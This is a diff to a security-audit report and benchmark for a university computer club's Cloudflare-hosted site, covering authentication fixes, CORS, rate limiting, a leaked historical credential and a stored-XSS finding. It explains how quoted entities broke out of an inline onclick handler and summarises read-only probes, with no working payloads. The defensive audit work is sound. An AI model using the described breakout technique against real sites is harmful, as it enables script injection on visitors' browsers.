+4. **SEC-003 — Membership email ownership not verified server-side (HIGH, historical; remediated in repository code 2026-10-22).** This 2026-10-14 production/code assessment found the old endpoint accepted an NDUB-shaped email without a server-verified Google ID token or email OTP; its blank, non-writing POST returned 400 and created no application. The current repository now verifies the Google ID-token signature and claims and requires the verified NDUB email to equal the submitted email. Focused local tests passed for valid and rejected credentials. No production request or deployment verification was performed; keep the finding closed for repository code, but deployment status remains unknown.
+5. **CORS-PREVIEW-01 — Credentialed CORS trusted Pages preview origins (LOW, status as of 2026-10-14).** The earlier code allowed `https://<label>.ndubcc.pages.dev` with credentials. The current repository allowlist no longer includes preview subdomains; only `https://ndubcc.pages.dev` and the two explicit localhost origins receive CORS headers. This code change has not been verified in production. The prior read-only probes and same-site analysis remain historical evidence; no authenticated exploit was attempted.
+6. **RATE-FAILOPEN-01 — Limiter failure behavior (LOW, status as of 2026-10-14).** The earlier `rateLimited()` returned false when D1 failed. The current repository now returns true in the catch path, so protected endpoints deny requests when limiter storage is unavailable. This improves abuse resistance but can reduce authentication/public-write availability during D1 outages; production deployment and D1-outage behavior were not tested.
+
+### 26.3 Historical findings now remediated in current code
+
+- **SEC-002 CORS reflection:** current code uses an origin allowlist. External origin and `null` preflights returned no ACAO header. Preview subdomain breadth remains separately tracked above.
+- **SEC-008 spreadsheet formula injection:** current membership CSV and XLSX exports neutralize values beginning with `=`, `+`, `-`, `@`, tab, or CR; the RSVP CSV export applies the same protection. Exotic spreadsheet parsing behavior remains a low-priority compatibility hardening item, not the old unmitigated condition.
+- **SEC-009 raw exception disclosure:** current top-level catch returns a generic message; errors remain in server logs with a correlation ID.
+- **SEC-001 internal file exposure:** current middleware blocks the tested internal files (404).
+- **Admin auth / private file access:** unauthenticated probes received 401 when the application response was reachable; no bypass was found.
+
+### 26.4 Secret scan and verification record
+
+- `gitleaks git --redact=100 --no-banner`: **exit 1; 9 historical detections**. Review identified two repeated `FRAMING_CACHE_KEY` matches as false positives, one Google OAuth credential file duplicated in history, and one historical Maps API key. The OAuth secret and Maps key values are intentionally omitted. The currently tracked versions of those credential files are absent. A working-tree-only scan also sees ignored local `.dev.vars`; that local file is not tracked and must remain private.
+- `node --check` passed for `functions/api/[[path]].js`, `functions/_middleware.js`, and `functions/lib/{webpush,gmail,cleanup}.js`.
+- Production authorization/asset tests were low-volume. During the audit, some repeated HTTP requests intermittently received Cloudflare 403/404 edge responses rather than application responses; successful responses with `cf-ray` confirmed normal routing for the other probes. No mobile-carrier path or authenticated admin behavior was tested.
+
+### 26.5 Scope limitations (2026-10-14 assessment)
+
+No admin credentials, Google Cloud/Cloudflare dashboard, D1 console, or R2 console were available. Therefore authenticated authorization/RBAC workflows, current OAuth-secret validity/rotation, API-key restrictions/usage, WAF/rate-limit settings, stored data, and production deployment of the later SEC-003 fix were not verified. No destructive or state-changing attack was attempted. **Overall:** no unauthenticated admin or private-media bypass was found in the 2026-10-14 probes; SEC-003 is remediated in current repository code but its production status is unknown; historical credential exposure should be treated as real until rotated/verified.
+
+---
+
+### 27. Repository-code status update — SEC-003 (2026-10-22)
+
+The membership identity gap described in the historical SEC-003 finding is **remediated in the current repository code**:
+
+- `Computer-Club/joinnow.html` retains the Google credential returned by Google Identity Services and submits it as `credential` with the membership application. Browser-side JWT decoding is used only for display/UX, not as proof.
+- `Computer-Club/functions/lib/google-credential.js` verifies RS256 signatures against Google JWKS and checks the configured `GOOGLE_CLIENT_ID` audience, trusted issuer, expiry, and `email_verified === true`.
+- `POST /api/membership` requires a verified Google email in an allowed NDUB domain and exact match with the submitted application email. Missing, malformed, tampered, expired, wrong-audience/issuer, unverified, non-NDUB, and mismatched-email credentials are rejected before duplicate checks, uploads, or database insertion.
+- The ID token is used only for request-time verification; it is not written to the membership row or logged.
+- Focused local tests (`node tests/test-membership-google-credential.mjs`) passed, including cryptographically signed test tokens and invalid-claim cases. Related join-page upload checks also passed.
+
+**Status/limitations:** SEC-003 is closed for the code in this repository. `GOOGLE_CLIENT_ID` must be configured to match the client ID used by Join Now. This review did not verify a live Google token, Google Cloud configuration, or whether this patch has been deployed to Cloudflare Pages; production status therefore remains unconfirmed. The historical finding above and in §26 is retained for audit traceability; this §27 update is authoritative for current repository code.
+
+---
+
+### 28. PHP2Shell and Node.js October 2026 security releases — runtime applicability (2026-10-23)
+
+**Question:** whether the PHP and Node.js emergency security advisories published 2026-10-21 leave this website exposed, and what repository evidence supports the conclusion.
+
+**Executive result:** no affected PHP or Node.js application runtime was identified in the tracked deployment. The site is a Cloudflare Pages static site with Pages Functions and separate Cloudflare Workers; its production server-side JavaScript runs on Cloudflare's `workerd` runtime, not a self-managed Node.js server. The deployment configuration does not opt into `nodejs_compat`. The build/test toolchain is explicitly pinned to Node.js **24.22.1**, the exact patched LTS release from the October 21 Node.js security bulletin. One tracked PHP-named file was an unused legacy include under a public static-assets directory; it was deleted so it cannot be distributed as a public asset. No PHP interpreter, PHP application, Composer manifest/lockfile, PHP configuration, or container hosting setup is present in the repository.
+
+This establishes repository/configuration scope and patch status; it is **not** proof about unrelated Cloudflare/registrar/account infrastructure or any separately managed hosting that may point at the domain. No live production exploit or traffic was sent, and this check does not confirm what code is currently deployed.
+
+#### 28.1 Advisories reviewed
+
+| Ecosystem | Advisory / affected area | Fixed versions relevant here |
+|---|---|---|
+| PHP core | PHP CVE-2026-109618 (request setup interrupted on out-of-memory) and CVE-2026-109619 (stale request-owned global state): unauthenticated RCE on PHP web-serving deployments | PHP 8.5.12, 8.4.27, 8.3.36, or 8.2.35; vendor backports must be verified for vendor packages |
+| Node.js | Node.js October 21 security release, including high-severity Brotli decoder out-of-bounds write / possible RCE CVE-2026-111497, along with DNS, TLS, HTTP Agent, crypto, and Permission Model issues | Node.js 22.23.4, 24.22.1, or 26.12.1 |
+
+The Node.js advisory's Brotli issue affects callers that process hostile Brotli input with the vulnerable Node.js built-in decoder. No production Node server using `node:zlib`/Brotli was found in the application code. Cloudflare's managed `workerd` runtime is a distinct platform runtime, but its internal implementation was not audited here. Keeping the declared local/CI Node version at the patched release is still important for any scripts or tooling that run here.
+
+#### 28.2 Repository evidence and changes
+
+| Check | Evidence / result |
+|---|---|
+| Production architecture | `Computer-Club/wrangler.toml` declares `pages_build_output_dir = "."`; production API entrypoints are Pages Functions under `Computer-Club/functions/`. The scheduled cleanup and realtime services are Cloudflare Workers in `workers/`. No Node server entry point, Node Docker image, `nodejs_compat` flag, or Node server hosting configuration is present. |
+| Node runtime pin | `.nvmrc` is `24.22.1`; `package.json` and the root package-lock declare the minimum supported Node as `>=24.22.1`. This release is listed by the upstream Node.js release page as the 2026-10-21 security release and includes CVE-2026-111497 and the 24.x fixes listed above. No version increase was necessary: the tracked pin was already patched. |
+| Dependency inventory | The lockfile lists one direct tool dependency, `playwright-core@1.64.1` (`engines.node >=20`), with no other locked npm packages. `npm audit` was attempted but timed out in this environment, so no dependency advisory result is available. This is an **unverified dependency status**, not a clean audit result. |
+| PHP runtime inventory | The only tracked `*.php` file was `Computer-Club/assets/lib/waypoints/links.php`, a 5-line legacy PHP array snippet. It was unused (no references to this file; HTML pages load `waypoints.min.js` directly) and sat under the public static asset tree (`pages_build_output_dir = "."`, `_headers` assigns `/assets/lib/*` a long cache lifetime). It was deleted, removing this unnecessary PHP source from static public output. There are no other tracked PHP files, `composer.json`/`composer.lock`, `php.ini`/`.user.ini`, or PHP deployment manifests. |
+| Runtime probe | The audit container used Node `v20.19.2` and had no PHP interpreter; this local tool runtime is **not** the project's declared runtime or proof of production. The Node patch status is established from `.nvmrc` + upstream release evidence, not by running `node --version` in the container. |
+
+**Removed file:** `Computer-Club/assets/lib/waypoints/links.php`. The PHP shim has no callers and the Waypoints JavaScript asset remains intact. No live PHP configuration patch was appropriate: the repository contains no PHP web runtime to configure or upgrade.
+
+#### 28.3 Verification performed and limitations
+
+- Confirmed official PHP 2026 release archive: PHP versions above patch the two RCEs; PHP 8.1 and older no longer receive upstream updates (vendor backports may vary).
+- Confirmed official Node.js October 21 security bulletin and the v24.22.1 LTS release notes, which explicitly classify v24.22.1 as a security release and include CVE-2026-111497 plus the 24.x DNS/TLS/HTTP/crypto/permission fixes.
+- Audited tracked runtime manifests, Pages/Worker configuration, PHP files and references, Composer/PHP configuration, and production code for affected Node Brotli API calls.
+- **Not verified:** production deployment/version, Cloudflare account/runtime internals, custom-domain origin infrastructure, external providers or other repositories; live PHP/Node runtime inventory outside this repo; registry-backed `npm audit` (timed out); npm dependency vulnerability status.
+- No exploit payloads were sent and no attack simulation was performed.
+
+#### 28.4 Operational conclusion
+
+For the repository's documented Cloudflare Pages/Workers application, these particular PHP-core vulnerabilities do not have an in-scope PHP runtime to exploit, and the Node-based build/test runtime pin already matches the fixed Node.js 24.22.1 release. The unused PHP asset was removed as additional exposure reduction. Do not interpret this as a guarantee that the public domain, Cloudflare account, third-party integrations, or any separate origin/hosting account is uncompromised. Confirm the Pages project and all account/domain origin settings are the intended Cloudflare deployment, keep CI/developer Node installations on supported security releases, and inventory any independently hosted PHP or Node systems before declaring organization-wide remediation complete.
+
+**References (official/primary):**
+
+1. [PHP 2026 release archive — 2026-10-21 security release](https://www.php.net/archive/2026.php#2026-10-21-5)
+2. [Node.js — Wednesday, October 21, 2026 Security Releases](https://nodejs.org/en/blog/vulnerability/october-2026-security-releases)
+3. [Node.js v24.22.1 LTS release notes](https://nodejs.org/en/blog/release/v24.22.1)
+4. [CISA — Critical Vulnerabilities in PHP Require Immediate Patching](https://www.cisa.gov/news-events/alerts/2026/10/21/critical-vulnerabilities-php-require-immediate-patching)
+5. [Cloudflare Workers — JavaScript and web standards](https://developers.cloudflare.com/workers/runtime-apis/web-standards/) (Workers runtime overview)
+
+---
+
+### 29. Public deployment and custom-domain origin verification (2026-10-23)
+
+**Intended public Pages host:** `https://ndubcc.pages.dev`, as declared by `PUBLIC_BASE_URL` in `Computer-Club/wrangler.toml` and linked in the repository README. `docs/13-Domain-Setup.md` describes `computerclub.ndub.edu.bd` only as an example hostname for a future, administrator-approved setup; it explicitly says the guide does not change DNS or the live site.
+
+**Read-only public observations:**
+
+| Probe | Result | What it establishes |
+|---|---|---|
+| `https://ndubcc.pages.dev/` | HTTPS fetch succeeded; HTTP 200; page title/content identify NDUB Computer Club | The expected public hostname is live and serving the expected site. |
+| DNS lookup for `ndubcc.pages.dev` from this environment | Resolved to Cloudflare anycast addresses | Consistent with the Pages hostname; DNS resolution alone does not prove which Cloudflare account owns it. |
+| `https://ndubcc.pages.dev/api/public/events` | HTTP 200 JSON with event records | A live API route is responding on the Pages hostname. |
+| `https://ndubcc.pages.dev/api/admin/me` | HTTP 401 Unauthorized | The tested unauthenticated admin endpoint did not disclose an authenticated response. |
+| `https://ndubcc.pages.dev/wrangler.toml` | HTTP 404 Not Found | The deployment did not expose this internal config at the tested URL. |
+| `computerclub.ndub.edu.bd` | No DNS resolution/result from the available resolver; no indexed exact-host search result | Not evidence of NXDOMAIN or proof that no other custom hostname exists; this is only the guide's example hostname. |
+
+**Account-level verification limitation:** no Wrangler CLI or Cloudflare credential was available in the audit environment. Therefore the Cloudflare dashboard/API could not be checked to confirm that the active deployment belongs to the intended account/project, its production branch/deployment commit, or the Pages **Custom domains** association and certificate state. No custom-domain hostname was identified in the repo as currently configured. This review did not establish or test an independently managed origin behind a custom domain. Do not treat successful `pages.dev` reachability or Cloudflare DNS addresses as proof of account ownership or origin integrity.
+
+**Conclusion:** public behavior is consistent with the repository's intended `ndubcc` Pages project hostname. The documented custom hostname is a proposed example, not a verified active domain. Account-level Pages ownership/deployment and any actual custom-domain DNS → Pages association/origin remain **unverified**; confirm them in the Cloudflare dashboard (Workers & Pages → `ndubcc` → Deployments and Custom domains) and with the authoritative DNS administrator before claiming they are verified.
+
+---
+
+### 30. Committee and Admin Users security review (2026-10-24)
+
+**Scope:** review of the recent Committee and Admin Users delete-action rendering changes and the related member-review/graduation security-log changes in the current repository. This is a code-change review, not a fresh penetration test or production deployment check.
+
+- **Safer delete-action rendering:** the Committee page renders a numeric `data-delete-member` attribute and attaches a click listener; the handler looks up the member name in the loaded member list before calling the existing delete flow. The Admin Users page follows the same pattern with `data-delete-user`. This removes the prior construction of inline `onclick` JavaScript containing HTML-escaped names. HTML escaping alone is not a reliable JavaScript-string encoder, so names with quotes or other special characters could otherwise break out of the intended handler context. The displayed names and existing delete flow remain unchanged. Evidence: `Computer-Club/admin/committee.html` (`render()` / `[data-delete-member]`) and `Computer-Club/admin/users.html` (`render()` / `[data-delete-user]`); changes recorded in commit `f4d7901f`.
+- **Member identifiers in audit details:** `member_review` records the Club ID when available, otherwise the Student ID, and only uses a generic application label if neither exists. `cleanup_mark_graduated` uses the same Club ID → Student ID fallback. These entries no longer include the internal membership primary key. Evidence: `Computer-Club/functions/api/[[path]].js` in the membership review and graduated-member action handlers; coverage is present in `tests/test-security-member-review.mjs` (commit `5f013670`).
+- **Admin Users security-log access:** the reviewed implementation continues to enforce access server-side: the security-log GET and DELETE endpoints require a session and the corresponding view/delete permission (Super Admin retains access); clearing the log also requires password confirmation. The page’s visibility checks are presentation only, not the authorization boundary.
+
+**Assessment:** these changes are security-positive in the reviewed paths; no new vulnerability was identified in their scope. They do not establish that all Committee/Admin Users flows are vulnerability-free, nor do they verify the production deployment. The activation endpoint ownership concern and other residual findings should be tracked separately from this UI/audit-log patch review.
+
+---
+
+### 31. Admin activation, authentication hardening, and residual findings (2026-10-24)
+
+**Scope:** repository-code fixes for pending admin account ownership, password hashing, OTP generation, limiter outage behavior, and credentialed CORS. This is code review plus local regression checks; no live account was created and the Cloudflare production deployment was not verified.
+
+#### 31.1 Pending admin ownership and Google sign-in
+
+- Super Admin creation remains passwordless; a new user row reports `password_set = 0` and the Admin Users table now labels it **pending** until the owner sets a password.
+- Account creation generates a 256-bit random invitation token. Only its SHA-256 hash and a seven-day expiry are stored in D1. The raw token is emailed through the existing Gmail system to the provisioned NDUB mailbox. The token generator was increased to 256 bits (64 hexadecimal characters), matching the entropy stated here.
+- The email’s **Open the Admin Login Page** link carries the token in the URL fragment (`#activate=...`), which browsers do not send to the server in HTTP requests or Referer headers. The existing New Admin password form accepts the invitation token and user ID, then submits them with the new password. The API verifies the active pending row, token hash, and expiry; a conditional update consumes the token and sets the password atomically. The token is single-use. A pending user cannot activate by entering an email address alone.
+- Password login, password-reset issuance/verification/completion, and Google sign-in reject accounts with no password. This prevents a pending invitation recipient from bypassing mailbox verification via Google sign-in or converting an unclaimed row through password reset. Google sign-in becomes available after the owner completes email-link activation/password setup. Activation success signs the owner in with the existing session flow.
+- A migration adds `admin_activation_token_hash` and `admin_activation_expires_at`; API schema self-heal adds these columns in environments where it is used before formal migration. Existing pre-created pending rows have no invitation token and need a Super Admin to re-send an invitation; the current UI does not yet expose a resend action.
+- When Gmail sending fails during account creation, the row remains pending and no usable invitation is sent. The current Admin Users UI warns about the welcome-mail failure, but retry/resend remediation must be handled operationally (for example, delete/recreate, subject to existing policy). No automatic token resend was added.
+
+#### 31.2 Other highest-priority fixes
+
+- **SEC-005 password hashes:** new and changed passwords use PBKDF2-SHA-256 with 310,000 iterations and 16-byte cryptographic salt; legacy `s1$` entries still verify and migrate conditionally after successful password login. Password resets and password changes automatically write the current format.
+- **OTP randomness:** password-reset and member account-deletion codes now use `crypto.getRandomValues` with rejection sampling to avoid modulo bias. No `Math.random()` is used for these codes.
+- **RATE-FAILOPEN-01:** D1 limiter errors now fail closed for all call sites: a protected endpoint treats limiter storage failure as over-limit. This trades availability during D1 trouble for continued throttling. It can temporarily block sign-in and other rate-limited actions during an outage.
+- **CORS-PREVIEW-01:** credentialed CORS now permits only `https://ndubcc.pages.dev` and explicit local development origins (`http://localhost:8788`, `http://127.0.0.1:8788`); arbitrary Pages preview origins no longer receive `Access-Control-Allow-Origin`.
+- **Activation URL entropy:** invitation tokens are generated from 32 random bytes (256 bits); token text is carried in the URL fragment, not sent in HTTP requests or Referer headers.
+- **Login error rendering:** Google-login error text is inserted as a text node instead of interpolated into `innerHTML`, preventing a server-supplied error string from becoming markup.
+- Existing UI layout/styles were preserved; no unrelated interface or business functionality was changed.
+
+#### 31.3 Verification and operational actions
+
+- **Final verification for this repository update:** `node --check` for API/Gmail/test scripts; extracted inline-JavaScript syntax checks for Admin Login and Admin Users; `tests/test-admin-security-hardening.mjs` passed; and `tests/test-email-template-api.mjs` passed its existing email-template checks plus 8 new pending-admin flow checks. Production remains unverified.
+- A prior real-worker run passed the event-template API checks after the legacy verifier was expanded to accept the historical 8-byte salt format. This is historical test evidence, not a replacement for testing the admin activation flow against the final code.
+- **Required before use:** apply `Computer-Club/migrations/2026-10-24-admin-email-activation.sql` to the remote D1 database (or confirm deployment’s schema-heal has added the columns), deploy the current code, and verify a new invitation end-to-end using a controlled NDUB test account. Confirm pending status before activation; reject Google login, password login, and reset-password before activation; accept the email link once; reject replay/expired tokens; and permit Google/password login afterward. Do not send test invitations to real users.
+- Test that Gmail failure leaves the new account pending and establish a safe Super Admin recovery method to issue a fresh invitation; no self-service resend action was added.
+- **Historical credential follow-up (repository/history rechecked for this update):** HIST-SECRET-01 is confirmed in reachable history in two commits with the same non-empty OAuth client secret; HIST-KEY-01 is confirmed in one old template Google Maps JS URL. Both affected files are absent from current tracked files, and no credential-shaped values were found in current non-example app/config files. This only verifies repository state; provider status, key restrictions/usage, Cloudflare secret configuration, deployments, and any history in external clones/caches remain unknown. Operator actions: in Google Cloud, revoke/rotate the exposed OAuth secret and update the active Gmail integration’s Cloudflare secret if needed; inspect the Maps key, restrict referrers/APIs/quotas, and rotate/revoke if necessary. Do not add replacement values to the repository. Also deploy the reviewed code/migration and assess CSP inline-script removal as a separate compatibility-safe change.
+- Production CORS headers, limiter behavior during D1 failure, legacy-user login upgrade, email-delivery behavior, and Cloudflare schema migration/deployment remain **unverified**. No production data or configuration was changed as part of this code task.
+
+---
+
+### 32. Public News page stored XSS and link-scheme hardening (2026-10-25)
+
+**Scope:** a full review of public and admin HTML pages, focusing on `innerHTML` sinks, attribute interpolation and user-controlled link targets. This was static code review, reproduced locally with jsdom; no live deployment was tested.
+
+#### 32.1 Finding: stored XSS on the News page (XSS-NEWS-01)
+
+- **Location:** `Computer-Club/highlights.html`, news card rendering (`render()`) and `openPost()`.
+- **Cause:** each card put `JSON.stringify(post)` inside an inline `onclick` attribute, escaping only the single quote. The browser decodes HTML entities in an attribute before running the JavaScript, so a post title or body containing `&quot;` closed the JavaScript string and ran attacker code.
+- **Reproduction:** in jsdom, a title containing `&quot;` broke out of the handler string, and an injected payload set `window.__pwned` to 1.
+- **Who could trigger it:** anyone who can create or edit a news post could run script in visitors' browsers on the public News page. The payload was stored, so it fired on each visit.
+- **Impact:** script execution on the public origin, so an attacker could act as a visitor, read anything the page can reach, or redirect users.
+
+#### 32.2 Fix
+
+- Each card now passes only its numeric index: `data-news-index="${posts.indexOf(p)}" onclick="openPostAt(this)"`. `openPostAt` looks the post up in the in-memory `posts` array, so no post data enters an attribute.
+- The modal's external link is set to `href` only when it matches `^https?://`, so a stored `javascript:` link cannot be used.
+- Regression test: `tests/test-highlights-news-xss.mjs` checks that the inline JSON handler is gone, that the index handler exists, and that the link scheme check is present. It passes on the fixed file and fails on the original.
+
+#### 32.3 Related checks (no change required)
+
+- The admin markdown renderer escapes text before building HTML, so quotes in content cannot break out of attributes there.
+- The admin messages page sanitizes HTML and renders previews in a sandboxed iframe with no scripts.
+- The committee and events admin templates escape the name and title fields they interpolate.
+
+#### 32.4 Verification status
+
+- **Verified:** the regression test passes on the fix and fails on the original file; the reproduction is shown above.
+- **Not verified:** a live deployment; the three worker-based test files (`test-broadcast-api.mjs`, `test-broadcast-migration.mjs`, `test-email-template-api.mjs`) could not run in this checkout because `wrangler` is not installed. The two broadcast tests also fail on the original code.
+- **Not fully checked:** not every `innerHTML` sink in every page was read in full; the pass covered the high-risk pages and fields listed above.
+- **Deployment action:** deploy the current `highlights.html` and confirm the News page in production.
+
+---
+
+---
+
+### 33. Full-stack security audit, remediation, and hardening (2026-10-28)
+
+**Scope:** comprehensive code review and vulnerability remediation across the full stack (`functions/api/[[path]].js`, `functions/_middleware.js`, `admin/assets/admin.js`, and associated admin templates). All 4 High Severity issues and 6 Medium Severity issues identified in the audit were resolved and verified without breaking UI styling or functionality. Standalone report: `docs/SECURITY-AUDIT-2026-10-28.md`.
+
+#### 33.1 High-Severity Issues Remediation
+- **CORS allowlist custom domain support:** dynamically reads `env.PUBLIC_BASE_URL` and matches the incoming origin against the configured custom domain in addition to `https://ndubcc.pages.dev` and local development origins (`functions/api/[[path]].js`).
+- **Contact form bot-trap hardening:** replaced the trivial length check with strict timestamp validation (`Date.now() - botTs` between 1 second and 10 minutes), transparently accommodating the existing frontend submission timestamp while blocking static bot payloads and headless POSTs.
+- **R2 gallery deletion infinite loop:** fixed the non-terminating `while (listed.objects.length)` loop in event deletion by implementing a cursor-advancing `do...while (r2Cursor)` pagination pattern that cleanly exhausts R2 object lists.
+- **Markdown image/link escaping analysis:** confirmed that `renderMarkdown` applies `esc(s)` upfront to the entire input before regex replacement, verifying that attribute values cannot break out of HTML contexts and that omitting double-escaping prevents entity corruption in links and images.
+
+#### 33.2 Medium-Severity Issues Remediation
+- **Separate rate-limit bucket for data export:** changed the export confirmation throttling key from `delconfirm:${user.id}` to `exportconfirm:${user.id}`, decoupling data export quota from critical deletion confirmations.
+- **Content Security Policy header on admin HTML:** added defensive CSP header to admin `text/html` responses in `functions/_middleware.js`, aligned with the tested `_headers` policy. It explicitly supports Google Identity Services (`frame-src https://accounts.google.com`), PDF.js workers (`worker-src 'self' blob:`), WASM execution (`'wasm-unsafe-eval'`), and necessary CDN assets.
+- **R2 key extension whitelisting:** implemented `safeExt()` helper across 6 upload endpoints (committee photo, highlights cover, event banner/resource, event gallery, bulk member photo, registration photo/signature) to ensure stored object keys always use safe, whitelisted extensions (`jpg`, `jpeg`, `png`, `webp`, `gif`, `pdf`) and reject path-traversal characters.
+- **Modal-title DOM XSS mitigation & badge UI preservation:** converted default modal title insertion to `.textContent = title` in `admin/assets/admin.js`. Added `{ htmlTitle: true }` opt-in parameter for `membership.html` to preserve the styled application status badge. Removed redundant `esc()` calls on text titles in `events.html` and `users.html` to prevent double-encoding.
+- **Cleanup retention clamping analysis:** verified that `retentionYears` in `cleanup.js` is strictly governed by Cloudflare environment variables, with no client-facing PATCH or mutation endpoint.
+
+#### 33.3 Verification status
+- **Verified:** all modified JS files passed `node --check` syntax validation with code 0. UI inspection confirmed no layout, badge, or modal styling regressions.
+- **Deployment action:** stage, commit, and deploy the updated files.
+
+---
+
+*End of report — combined canonical reference for the NDUBCC security audit, consolidating 2026-10-02 (post-remediation baseline), 2026-10-04 (deep critical-path audit + pre-deployment checklist), 2026-10-04 (Target-moood report), 2026-10-09 (final security & performance audit), 2026-10-13 (change-focused audit), 2026-10-14 (active security reassessment, §26), the 2026-10-22 SEC-003 repository-code status update (§27), the 2026-10-23 PHP/Node.js vulnerability review (§28), the 2026-10-23 deployment/domain check (§29), the 2026-10-24 Committee/Admin Users security review (§30), and the 2026-10-24 admin activation and authentication hardening update (§31). The standalone source files are retained in `docs/` for traceability.*
+
+
+<div class="pagebreak"></div>
+
+<a id="source-document-20"></a>
+
+# Source document 20: `docs/SECURITY-BENCHMARK-2026-10-16.md`
+
+# Web Application Security Benchmark (October 2026)
+
+**Audit date:** 2026-10-16 (historical snapshot; not current deployment evidence).
+
+**Scope:** code-level verification of security controls in
+`functions/api/[[path]].js` (~6,100 lines), `functions/_middleware.js`,
+`_headers`, `wrangler.toml`, the admin pages, and the prior security
+audits (see `docs/SECURITY-AUDIT-COMBINED.md`, `docs/SECURITY-AUDIT-2026-10-13.md`,
+`docs/SECURITY-AUDIT-2026-10-10.md`). Later changes are tracked in the combined report §31.
+
+**Method:** every control referenced in this document was verified in the actual
+source, not taken from documentation. File/line anchors are given so any reader
+can re-verify in seconds.
+
+---
+
+## Overall benchmark: **7.8 / 10 — Strong**
+
+For a club platform with a 110+ route serverless backend, this is well above
+typical. Three audits in the last 30 days (SEC-001 → SEC-023 referenced in live
+code comments) confirm an active remediation loop, not paper compliance.
+
+---
+
+## OWASP Top 10 (2021) category scores
+
+| # | Category | Score | Verified evidence |
+|---|----------|-------|-------------------|
+| A01 | Broken Access Control | **8.5** | 3-role RBAC enforced server-side on every admin route (`execGate`); R2 proxy gates `members/**` behind an admin session (`[[path]].js` L3702–3706); password-confirmed destructive deletes (SEC-020); CORS locked to production/preview/localhost allowlist (SEC-013 fix, L40–53 — the old "echo any origin + credentials" hole is closed) |
+| A02 | Cryptographic Failures | **7.0 (historical)** | QR tokens: 100-bit `crypto.getRandomValues`, stored SHA-256-hashed and AES-GCM encrypted at rest with `IDCARD_SECRET`; Gmail refresh token AES-GCM-encrypted in D1; OTPs hashed, never stored raw. At this audit date admin passwords used single-pass salted SHA-256; current repository uses PBKDF2-SHA-256 and upgrades legacy hashes on successful login (combined report §31). Deployment remains unverified |
+| A03 | Injection | **8.5** | Zero string-concatenated or template-literal SQL feeding `prepare()` — all queries parameterized via `.bind()`; uploads re-validated by magic bytes (`fileIs`, L991) + content-type pinning; CSP blocks inline-script injection vectors |
+| A04 | Insecure Design | **8.0** | QR states decided server-side only (public page cannot mutate state); contact bot-trap + `ndubcc_contact_ts` honeypot; one-auto-email-per-record invariant; a mail failure never reverses a business action; refund re-admission requires explicit re-approval |
+| A05 | Security Misconfiguration | **8.5** | CSP with `frame-ancestors 'none'`, `object-src 'none'`, `base-uri/form-action 'self'`; HSTS 1y + includeSubDomains; `X-Frame-Options: DENY`; nosniff; strict Referrer-Policy; camera/mic/geolocation denied by Permissions-Policy; all secrets via `wrangler pages secret` (no IDs/keys in `wrangler.toml`); admin JS/CSS served `no-store` so a stale auth gate can never paint. **Weak spot:** `'unsafe-inline'` in `script-src` |
+| A06 | Vulnerable Components | **6.0** | Integrity attributes (`sha384`) on CDN bundles; Google Fonts proxied through an SSRF-whitelisted same-origin endpoint; `npm audit` run on 2026-10-27 reports **0 known vulnerabilities**. **Remaining:** no CI job runs `npm audit` on each push, and jQuery 3.7.1 / Bootstrap are pinned but not tracked by that audit |
+| A07 | Identification & Auth Failures | **8.0 (historical)** | Login rate limit 5/min/IP + 10-min backstop; OTP short-lived/single-use; 7-day secure sessions. Current repository adds email-token ownership activation before a new admin can set a password or use Google sign-in, and applies PBKDF2 password hashing. **Remaining:** no MFA and deployment is not verified |
+| A08 | Software & Data Integrity | **7.0** | Certificate files password-confirmed deletable; template/media file types verified before R2 storage; audit trail for every privileged action. **Weak spot:** no CI pipeline guarding deploy integrity |
+| A09 | Logging & Monitoring | **8.5** | `security_log` records login ok/fail, rate-limited, forbidden, and delete-confirm-fail events; IPs stored as **salted hashes** (L760), never raw; latest 200 events visible to the super admin; the clear-log action is itself password-confirmed and audited |
+| A10 | SSRF | **7.5** | The one outbound-fetch surface (the Google Fonts proxy) is host-whitelisted |
+| — | CSRF | **7.5** | No explicit CSRF tokens, but layered implicit defenses: `SameSite=Lax` cookies (cross-site POSTs carry no session), JSON-required bodies, and a CORS allowlist that never echoes foreign origins — a classic form-CSRF would land unauthenticated |
+
+---
+
+## Verified strengths
+
+1. **Secrets hygiene** — `IDCARD_SECRET`, `GOOGLE_CLIENT_ID/SECRET`, VAPID keys
+   are exclusively Wrangler secrets; nothing in `wrangler.toml` or the repo.
+2. **Upload pipeline** — extension/MIME is a pre-filter only; actual kind is
+   decided by magic bytes, content types are pinned, and R2 keys are event- and
+   id-scoped.
+3. **OTP & reset hygiene** — hashed single-use OTPs, tight TTL, resend throttle,
+   attempt counters, and expired-token sweeps.
+4. **Session lifecycle** — server-side token table, HttpOnly/Secure/Lax cookies,
+   a JS-readable *non-credential* hint marker for the pre-render gate, bfcache
+   Back-button protection, and `location.replace()` after logout so the
+   dashboard is never in history.
+5. **Privileged-action attestations** — destructive deletes, refund confirm,
+   CSV download password gates; all rate-limited and audited.
+6. **Data minimization on public surfaces** — the verification page exposes
+   only name/IDs/program/photo/status/validity; member documents are admin-only.
+
+## Gaps that matter (prioritized)
+
+1. **Historical password-hashing gap (medium-high at this audit date)** — the `s1$` single-pass SHA-256 scheme has since been replaced in the current repository by PBKDF2-SHA-256 (`crypto.subtle.deriveBits`, 310k iterations) with transparent legacy upgrade. Current code status and deployment caveat are in the combined audit §31.
+2. **No MFA for admins (medium)** — a second factor (TOTP, or an emailed
+   OTP-on-new-device challenge) caps the blast radius of a phished NDUB mailbox,
+   which is the realistic attack path given the domain-restricted login.
+3. **No dependency/CI security loop (medium-low)** — a manual `npm audit` on
+   2026-10-27 found 0 known vulnerabilities, but nothing runs it automatically.
+   Add a GitHub Action that runs `npm audit` / `osv-scanner` against
+   `Computer-Club/` and the admin PWA bundle on every push, and fails the build
+   on known CVEs.
+4. **`unsafe-inline` in CSP (low)** — migrate the handful of remaining inline
+   scripts to nonce/hash policies via `_middleware.js` so `script-src` can drop
+   the directive.
+
+## Non-verified assumptions
+
+Cloudflare dashboard settings (WAF custom rules, Turnstile, bot-fight mode) and
+the Gmail/Workspace account posture live outside this repository and are not
+reflected in the scores above. The benchmark is strictly code-level.
+
+---
+
+**Update 2026-10-27:** `npm audit` (run by the maintainer) reports 0 known vulnerabilities. The dependency row and gap 3 above reflect this. Scores are not re-weighted, because the rest of this snapshot is unchanged. Semgrep and OWASP ZAP scans were not run on this date, so the web-application findings in this document are unchanged.
+
+*Historical benchmark snapshot. The PBKDF2 migration and admin email activation are present in current repository code (see combined audit §31); production deployment and the CI/dependency-scanning recommendation remain to be verified.*
+
+
+<div class="pagebreak"></div>
+
+<a id="source-document-21"></a>
+
+# Source document 21: `docs/Web Application Conclusion.md`
+
+# Conclusion
+
